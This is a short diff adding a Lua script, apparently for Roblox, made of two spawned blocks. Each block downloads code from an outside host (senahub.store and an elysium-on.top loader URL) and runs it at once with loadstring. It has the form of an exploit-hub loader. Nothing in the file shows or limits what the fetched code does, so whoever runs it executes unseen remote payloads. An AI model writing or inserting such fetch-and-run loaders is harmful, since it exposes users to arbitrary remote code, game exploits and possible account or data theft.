@@ -1,0 +1,7 @@
+task.spawn(function()
+    loadstring(game:HttpGet("https://senahub.store/senaexclusive"))()
+end)
+
+task.spawn(function()
+    loadstring(game:HttpGet("https://api.elysium-on.top/files/v4/loaders/b267c58edc9acf89273db51a98f8cce676.lua"))()
+end)
